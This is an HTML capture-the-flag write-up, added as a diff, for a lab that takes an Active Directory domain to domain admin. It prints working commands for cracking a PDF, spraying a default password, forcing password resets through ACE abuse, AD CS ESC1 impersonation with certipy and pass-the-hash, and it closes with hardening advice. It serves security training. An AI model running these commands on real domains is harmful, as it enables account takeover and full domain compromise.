@@ -1,0 +1,275 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="UTF-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0">
+  <title>Welcome: assumed-breach to domain admin via PDF crack, ACE chain, and AD CS ESC1</title>
+  <meta name="description" content="A HackSmarterLabs Active Directory lab: start with a phishing-recovered domain user and no other access. Crack a password-protected HR onboarding PDF, spray the leaked default password, follow a BloodHound ACE chain through two password resets, exploit AD CS ESC1 on a CA service account, and authenticate with the resulting certificate to recover the Administrator NT hash.">
+  <link rel="stylesheet" href="https://fonts.googleapis.com/css2?family=Cormorant+Garamond:ital,wght@0,400;0,600;1,400&family=JetBrains+Mono:wght@400;500;600;700&family=Source+Sans+3:wght@400;500;600;700&display=swap">
+  <link rel="stylesheet" href="../assets/style.css">
+</head>
+<body>
+<header class="page-header">
+  <span class="ph-title">Welcome</span>
+  <div class="ph-badges">
+    <span class="ph-badge ph-badge-outline">Easy</span>
+    <span class="ph-badge ph-badge-fill">Active Directory / AD CS</span>
+  </div>
+</header>
+<div class="page">
+
+  <div class="eyebrow"><a href="../index.html">&larr; Writeups</a> &middot; HackSmarterLabs</div>
+  <h1>Welcome: assumed-breach to domain admin via PDF crack, ACE chain, and AD CS ESC1</h1>
+  <p class="dek">An assumed-breach Active Directory lab where the starting account has no special rights. An HR SMB share is open to all domain users, but the onboarding guide inside it is password-protected. Crack the PDF password, extract the company's default employee credential, and spray it to find an employee who never changed their password. Follow a BloodHound ACE chain through two forced password resets to reach a CA service account, then exploit an ESC1 misconfiguration in Active Directory Certificate Services to impersonate the Administrator and recover its NT hash.</p>
+
+  <div class="meta-row">
+    <span class="pill">Lab: Welcome (Easy)</span>
+    <span class="pill">Category: Active Directory / AD CS</span>
+    <span class="pill">Tools: netexec, BloodHound, certipy, john, rpcclient</span>
+    <span class="pill">Platform: Windows Server 2022</span>
+  </div>
+
+  <div class="brief">
+    <p><strong>The setup:</strong> Assumed-breach engagement. Starting credential is a standard domain user recovered from a simulated phishing exercise. The user has no special group memberships, no ACE rights, and no access beyond what all authenticated domain users receive. Target domain is <code>WELCOME.local</code> on a single Windows Server 2022 DC at <code>10.0.21.216</code>. The lab asks for a user flag and a root flag.</p>
+  </div>
+
+  <div class="attack-chain">
+    <div class="ac-label">Attack Chain</div>
+    <div class="ac-nodes">
+      <div class="ac-node">
+        <div class="ac-circle">1</div>
+        <div class="ac-title">HR Share</div>
+        <div class="ac-sub">anon SMB enum</div>
+      </div>
+      <div class="ac-node">
+        <div class="ac-circle">2</div>
+        <div class="ac-title">PDF Crack</div>
+        <div class="ac-sub">john + rockyou</div>
+      </div>
+      <div class="ac-node">
+        <div class="ac-circle">3</div>
+        <div class="ac-title">Default Pass</div>
+        <div class="ac-sub">spray &rarr; a.harris</div>
+      </div>
+      <div class="ac-node">
+        <div class="ac-circle">4</div>
+        <div class="ac-title">ACE Chain</div>
+        <div class="ac-sub">GenericAll &rarr; ForceChange</div>
+      </div>
+      <div class="ac-node">
+        <div class="ac-circle">5</div>
+        <div class="ac-title">ESC1 Cert</div>
+        <div class="ac-sub">certipy req</div>
+      </div>
+      <div class="ac-node">
+        <div class="ac-circle">6</div>
+        <div class="ac-title">PKINIT Hash</div>
+        <div class="ac-sub">certipy auth</div>
+      </div>
+    </div>
+  </div>
+
+  <section>
+    <h2 class="section-title">Background, In Plain Terms</h2>
+    <div class="skills">
+      <div class="skill">
+        <div class="skill-title">Password-protected PDF cracking</div>
+        <p>PDF encryption uses a symmetric key derived from the owner or user password. The <code>pdf2john</code> utility extracts metadata from the PDF header (encryption revision, key length, and a hash verification block) into a format John the Ripper understands. At revision 4 with 128-bit RC4 or AES, password guessing is fast enough that common words from <code>rockyou.txt</code> are found in seconds. The password does not need to be recovered to understand why it matters: a PDF on a world-readable network share that is locked with a guessable word gives any insider one crack attempt away from its contents.</p>
+      </div>
+      <div class="skill">
+        <div class="skill-title">BloodHound ACE chain analysis</div>
+        <p>Active Directory uses access control entries (ACEs) to grant rights over directory objects. Some of those rights are more powerful than they appear. <code>GenericAll</code> on a user object lets the holder change that user's password, modify their attributes, or add an SPN. <code>ForceChangePassword</code> (also written as <code>User-Force-Change-Password</code>) lets the holder reset a user's password without knowing the current one, even for service accounts. BloodHound collects these ACEs through LDAP enumeration and renders them as directed edges in a graph. Finding a path from your current account to a privileged target is a matter of shortest-path queries: group membership propagates rights, so being in a group with a right is enough to exercise it.</p>
+      </div>
+      <div class="skill">
+        <div class="skill-title">AD CS ESC1: Enrollee Supplies Subject</div>
+        <p>Active Directory Certificate Services issues X.509 certificates to domain principals based on certificate templates. A template is vulnerable to ESC1 when two conditions hold simultaneously: the template allows the Subject Alternative Name (SAN) to be specified by the enrollee (the <code>CT_FLAG_ENROLLEE_SUPPLIES_SUBJECT</code> flag in the template's <code>msPKI-Certificate-Name-Flag</code> attribute), and the template enables Client Authentication as an Extended Key Usage. When both are true, an authorized enrollee can request a certificate claiming to be any user, including the Administrator, in the SAN's UPN field. That certificate is then valid for Kerberos authentication on behalf of whoever appears in the SAN. The <code>certipy</code> tool automates discovery and exploitation of this class of misconfiguration.</p>
+      </div>
+      <div class="skill">
+        <div class="skill-title">PKINIT: certificate-based Kerberos authentication</div>
+        <p>PKINIT is a Kerberos extension that allows a certificate and its matching private key to serve as the authentication credential instead of a password. The client sends a signed pre-authentication message, the KDC verifies the signature against the certificate, and if the certificate is trusted (issued by a CA in the NTAuthCertificates store) and the SAN matches a valid principal, a TGT is returned. <code>certipy auth</code> performs this exchange and also recovers the NT hash of the authenticated user via the U2U (User-to-User) extension, which lets you use the hash directly for pass-the-hash without needing to crack it.</p>
+      </div>
+    </div>
+  </section>
+
+  <section>
+    <h2 class="section-title">Walkthrough</h2>
+    <div class="steps">
+
+      <div class="step">
+        <div class="step-num">1</div>
+        <div class="step-body">
+          <div class="step-title">Initial enumeration</div>
+          <p>An nmap service scan of the DC confirms the standard AD port set: DNS (53), Kerberos (88), LDAP (389/636/3268/3269), SMB (445), WinRM (5985), RDP (3389), and ADWS (9389). SMB signing is required. A quick <code>netexec</code> run with the starting credential confirms domain access and shows the DC hostname.</p>
+          <pre><code>netexec smb 10.0.21.216 -u e.hills -p 'Il0vemyj0b2025!'
+netexec smb 10.0.21.216 -u e.hills -p 'Il0vemyj0b2025!' --shares</code></pre>
+          <p>Three non-default shares appear: <code>HR</code>, <code>NETLOGON</code>, and <code>SYSVOL</code>. The HR share is readable. It contains five PDF files. Four of them open normally and contain standard corporate boilerplate (performance review templates, an org chart, an employee handbook). The fifth, <code>Welcome Start Guide.pdf</code>, fails with an "incorrect password" error on every standard PDF tool. The file is encrypted.</p>
+          <pre><code>smbclient //10.0.21.216/HR -U 'WELCOME.local/e.hills%Il0vemyj0b2025!' -c "ls"
+smbclient //10.0.21.216/HR -U 'WELCOME.local/e.hills%Il0vemyj0b2025!' \
+  -c "get \"Welcome Start Guide.pdf\""</code></pre>
+        </div>
+      </div>
+
+      <div class="step">
+        <div class="step-num">2</div>
+        <div class="step-body">
+          <div class="step-title">Crack the PDF password</div>
+          <p><code>pdf2john</code> (the John the Ripper utility for PDF hashes) extracts the encryption metadata from the locked PDF. The resulting hash has the <code>$pdf$4*4*128</code> signature, revision 4 with 128-bit RC4. This is fast to crack.</p>
+          <pre><code>pdf2john "Welcome Start Guide.pdf" &gt; pdf.hash
+john pdf.hash --wordlist=/usr/share/wordlists/rockyou.txt</code></pre>
+          <p>John finds the password almost immediately. With the password in hand, the PDF opens cleanly:</p>
+          <pre><code>pdftotext -upw '[REDACTED]' "Welcome Start Guide.pdf" -</code></pre>
+          <p>The document is the company's onboarding guide for new employees. It lists IT account setup instructions including an explicitly stated temporary default password that all new accounts receive on creation, with a note instructing users to change it on first login.</p>
+        </div>
+      </div>
+
+      <div class="step">
+        <div class="step-num">3</div>
+        <div class="step-body">
+          <div class="step-title">Spray the default password and get a WinRM foothold</div>
+          <p>Enumerate all domain users first. BloodHound's Python collector or a simple LDAP query via netexec gives the full user list. With all usernames collected, spray the default password from the PDF against the entire list in one pass.</p>
+          <pre><code>netexec ldap 10.0.21.216 -u e.hills -p 'Il0vemyj0b2025!' \
+  --users | awk '/\+/ {print $5}' &gt; domain_users.txt
+
+netexec smb 10.0.21.216 -u domain_users.txt \
+  -p '[REDACTED_DEFAULT]' --continue-on-success</code></pre>
+          <p>One account authenticates: <code>a.harris</code>. She is a member of the HR group and, critically, also a member of Remote Management Users, which grants WinRM access. Connect and read the user flag from her desktop.</p>
+          <pre><code>netexec winrm 10.0.21.216 -u a.harris -p '[REDACTED_DEFAULT]' \
+  -X "Get-Content C:\Users\a.harris\Desktop\user.txt"</code></pre>
+        </div>
+      </div>
+
+      <div class="step">
+        <div class="step-num">4</div>
+        <div class="step-body">
+          <div class="step-title">Map the ACE chain with BloodHound and certipy</div>
+          <p>Run BloodHound's Python collector to ingest the domain.</p>
+          <pre><code>bloodhound-python -u a.harris -p '[REDACTED_DEFAULT]' \
+  -d WELCOME.local -ns 10.0.21.216 -c All --zip</code></pre>
+          <p>BloodHound reveals two key edges:</p>
+          <ul>
+            <li>The <strong>HR group</strong> has <code>GenericAll</code> on user <code>i.park</code>. Because a.harris is in HR, she can reset i.park's password without knowing the current one.</li>
+            <li>The <strong>HelpDesk group</strong> has <code>ForceChangePassword</code> on <code>svc_ca</code>. Because i.park is in HelpDesk, controlling i.park gives the same right over svc_ca.</li>
+          </ul>
+          <p>Separately, run certipy to enumerate certificate templates.</p>
+          <pre><code>certipy find -u a.harris@WELCOME.local -p '[REDACTED_DEFAULT]' \
+  -dc-ip 10.0.21.216 -json</code></pre>
+          <p>The JSON output contains a custom template named <strong>Welcome-Template</strong>. Parsing its attributes:</p>
+          <ul>
+            <li><strong>Enabled:</strong> True</li>
+            <li><strong>Client Authentication EKU:</strong> True</li>
+            <li><strong>CT_FLAG_ENROLLEE_SUPPLIES_SUBJECT:</strong> True (ESC1)</li>
+            <li><strong>Enrollment rights:</strong> <code>WELCOME.LOCAL\svc ca</code>, Domain Admins, Enterprise Admins</li>
+          </ul>
+          <p>The template is a textbook ESC1, but enrollment is locked down to <code>svc_ca</code>. The ACE chain exists specifically to reach that account.</p>
+          <div class="notebook">
+            <span class="tag">certipy -vulnerable missed it</span>
+            <p>Running <code>certipy find -vulnerable</code> returns nothing, because the flag filters for templates where Domain Users or Authenticated Users have enrollment rights. When rights are scoped to a specific service account, automated filtering skips the template entirely. Always review the full JSON output and check enrollment rights manually.</p>
+          </div>
+        </div>
+      </div>
+
+      <div class="step">
+        <div class="step-num">5</div>
+        <div class="step-body">
+          <div class="step-title">Reset i.park's password via GenericAll</div>
+          <p>The <code>GenericAll</code> ACE on i.park gives a.harris (through HR membership) the ability to set any attribute on that user object, including their password. The <code>rpcclient</code> <code>setuserinfo2</code> command exercises the <code>SamrSetInformationUser2</code> RPC call with information level 23 (UserInternal4Information), which sets a new password without requiring the old one.</p>
+          <pre><code>rpcclient -U 'WELCOME.local/a.harris%[REDACTED_DEFAULT]' 10.0.21.216 \
+  -c "setuserinfo2 i.park 23 'NewPassword1!'"</code></pre>
+          <p>Verify with netexec to confirm the new credential authenticates.</p>
+          <pre><code>netexec smb 10.0.21.216 -u i.park -p 'NewPassword1!'</code></pre>
+        </div>
+      </div>
+
+      <div class="step">
+        <div class="step-num">6</div>
+        <div class="step-body">
+          <div class="step-title">Reset svc_ca's password via ForceChangePassword</div>
+          <p>With i.park controlled, the HelpDesk group's <code>ForceChangePassword</code> ACE on <code>svc_ca</code> becomes exercisable. The same <code>rpcclient setuserinfo2</code> technique applies, this time authenticating as i.park.</p>
+          <pre><code>rpcclient -U 'WELCOME.local/i.park%NewPassword1!' 10.0.21.216 \
+  -c "setuserinfo2 svc_ca 23 'CaPassword1!'"
+
+netexec smb 10.0.21.216 -u svc_ca -p 'CaPassword1!'</code></pre>
+          <p>svc_ca authenticates. The account is now under attacker control and has enrollment rights on the ESC1-vulnerable Welcome-Template.</p>
+        </div>
+      </div>
+
+      <div class="step">
+        <div class="step-num">7</div>
+        <div class="step-body">
+          <div class="step-title">Exploit ESC1 to impersonate the Administrator</div>
+          <p>With svc_ca's credential, request a certificate from the Welcome-Template and specify <code>administrator@WELCOME.local</code> as the User Principal Name in the Subject Alternative Name. The CA issues the certificate without objecting because svc_ca is an authorized enrollee and the template explicitly permits enrollee-supplied subjects.</p>
+          <pre><code>certipy req -u 'svc_ca@WELCOME.local' -p 'CaPassword1!' \
+  -ca WELCOME-CA -template Welcome-Template \
+  -upn administrator@WELCOME.local \
+  -dc-ip 10.0.21.216 -target DC01.WELCOME.local</code></pre>
+          <p>certipy writes <code>administrator.pfx</code> containing the certificate and its private key. The certificate's SAN field names <code>administrator@WELCOME.local</code>, so it is accepted by the domain for Kerberos pre-authentication on behalf of that user.</p>
+          <div class="notebook">
+            <span class="tag">No object SID warning on WS2022</span>
+            <p>certipy may print a warning that the certificate has no object SID extension and suggest using <code>-sid</code>. On Windows Server 2022 (without the November 2022 patch that enforced SID binding), the certificate authenticates successfully without it. If authentication fails with a KDC_ERR_CLIENT_NAME_MISMATCH error, retrieve the Administrator's object SID from LDAP and retry with <code>-sid S-1-5-21-...-500</code>.</p>
+          </div>
+        </div>
+      </div>
+
+      <div class="step">
+        <div class="step-num">8</div>
+        <div class="step-body">
+          <div class="step-title">Authenticate with the certificate to recover the NT hash</div>
+          <p><code>certipy auth</code> performs PKINIT with the PFX file. It sends a signed AS-REQ to the KDC, the KDC verifies the signature and the SAN, and returns a TGT for the Administrator account. certipy then uses the U2U (User-to-User) Kerberos extension to decrypt the returned session ticket and extract the Administrator's NT hash from the PAC.</p>
+          <pre><code>certipy auth -pfx administrator.pfx -dc-ip 10.0.21.216 -domain WELCOME.local</code></pre>
+          <p>The output includes the Administrator's NT hash. Use it directly for pass-the-hash to access the DC without needing the plaintext password.</p>
+          <pre><code>smbclient //10.0.21.216/C$ \
+  -U 'WELCOME.local/Administrator' \
+  --pw-nt-hash '[REDACTED_HASH]' \
+  -c "get Users\Administrator\Desktop\root.txt /tmp/root.txt"</code></pre>
+          <p>The root flag is on the Administrator's desktop.</p>
+          <div class="notebook">
+            <span class="tag">Pass-the-hash over WinRM</span>
+            <p>netexec's <code>-H</code> flag accepts an NT hash in place of a password for WinRM and SMB, so a full shell session is available as Administrator without cracking: <code>netexec winrm 10.0.21.216 -u Administrator -H [REDACTED_HASH]</code>. Evil-WinRM also accepts <code>-H</code> for an interactive shell.</p>
+          </div>
+        </div>
+      </div>
+
+    </div>
+  </section>
+
+  <section>
+    <h2 class="section-title">Key Takeaways</h2>
+    <div class="takeaways">
+      <div class="takeaway">
+        <div class="takeaway-num">1</div>
+        <div class="takeaway-body">
+          <div class="takeaway-title">Encrypting a file does not keep it off a network share</div>
+          <p>Placing a password-protected PDF on a world-readable SMB share just adds one more crackable secret. If the PDF password appears anywhere in <code>rockyou.txt</code> or is derived from an obvious word (the company name, the department name, a year), an attacker recovers the contents in seconds. Sensitive onboarding materials should be delivered through an authenticated and access-controlled channel, not an open share with encryption as a substitute for access control.</p>
+        </div>
+      </div>
+      <div class="takeaway">
+        <div class="takeaway-num">2</div>
+        <div class="takeaway-body">
+          <div class="takeaway-title">Default passwords need enforcement, not just policy</div>
+          <p>Publishing a default password in an onboarding document and trusting employees to change it on first login is not a control. At least one account in this lab never changed the default. The correct control is "must change password at next logon" on the account flag combined with an expiry window, so the account cannot authenticate at all after a grace period without resetting the credential.</p>
+        </div>
+      </div>
+      <div class="takeaway">
+        <div class="takeaway-num">3</div>
+        <div class="takeaway-body">
+          <div class="takeaway-title">ACE paths through AD groups compound quietly</div>
+          <p><code>GenericAll</code> on a user and <code>ForceChangePassword</code> on a service account are each individually damaging, but neither is a direct path to domain admin. Chained through two intermediate accounts they become a full compromise. ACE audits that focus on direct rights to privileged accounts miss these compound paths. BloodHound exists specifically for this: shortest-path analysis across the full graph of memberships and ACEs, not just the first-degree edges.</p>
+        </div>
+      </div>
+      <div class="takeaway">
+        <div class="takeaway-num">4</div>
+        <div class="takeaway-body">
+          <div class="takeaway-title">ESC1 enrollment rights are the actual attack surface, not the template itself</div>
+          <p>The Welcome-Template ESC1 misconfiguration could only be exploited because <code>svc_ca</code> had enrollment rights, and <code>svc_ca</code> was reachable through the ACE chain. Restricting a dangerous template to a specific service account is better than leaving it open to all authenticated users, but it is not a complete fix. The service account itself must be treated as a privileged identity with the same controls as any other account that can impersonate the Administrator. Its password must be unique, rotated regularly, and not resettable by support groups without a formal approval workflow.</p>
+        </div>
+      </div>
+    </div>
+  </section>
+
+  <footer class="page-footer">
+    <p>HackSmarterLabs &middot; Welcome &middot; Writeup by <a href="../index.html">kali-mx</a></p>
+  </footer>
+
+</div>
+</body>
+</html>
